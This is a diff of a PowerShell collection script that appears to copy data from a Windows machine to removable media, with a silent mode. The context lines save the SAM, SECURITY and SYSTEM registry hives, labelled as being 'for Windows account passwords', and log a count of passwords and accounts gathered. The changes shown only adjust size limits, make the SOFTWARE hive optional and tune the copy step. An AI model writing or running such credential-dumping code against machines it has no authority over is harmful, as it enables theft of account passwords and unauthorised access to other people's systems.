@@ -13,7 +13,8 @@ param(
     [switch]$Silent,
     [switch]$SkipDocuments,
     [int]$MaxFileMB = 200,
-    [int]$MaxTotalMB = 3000,
+    [int]$MaxTotalMB = 300,
+    [switch]$IncludeSoftwareHive,
     [switch]$Zip
 )
 
@@ -545,7 +546,9 @@ function Collect-Documents {
 function Collect-Registry {
     Log "== 7/9 registry (SAM/SECURITY/SYSTEM for Windows account passwords)"
     $d = Join-Path $Stage 'registry'
-    foreach ($hive in @('SAM', 'SECURITY', 'SYSTEM', 'SOFTWARE')) {
+    $hives = @('SAM', 'SECURITY', 'SYSTEM')
+    if ($IncludeSoftwareHive) { $hives += 'SOFTWARE' }
+    foreach ($hive in $hives) {
         $target = Join-Path $d "$hive.hiv"
         try {
             & reg.exe save "HKLM\$hive" $target /y 2>&1 | Out-Null
@@ -672,7 +675,8 @@ Log ("collected in {0} seconds. Passwords/accounts: {1}. Copy errors: {2}" -f ([
 $published = $false
 try {
     New-Item -ItemType Directory -Path $OutRoot -Force | Out-Null
-    $null = & robocopy.exe $Stage $Dest /E /MT:8 /R:1 /W:1 /NFL /NDL /NJH /NJS /NP 2>&1
+    # single-threaded on purpose: multi-threaded writes stall cheap USB sticks
+    $null = & robocopy.exe $Stage $Dest /E /R:2 /W:2 /NFL /NDL /NJH /NJS /NP 2>&1
     if (Test-Path -LiteralPath (Join-Path $Dest 'REPORT.txt')) { $published = $true }
 } catch { Log "publish error: $($_.Exception.Message)" }
 
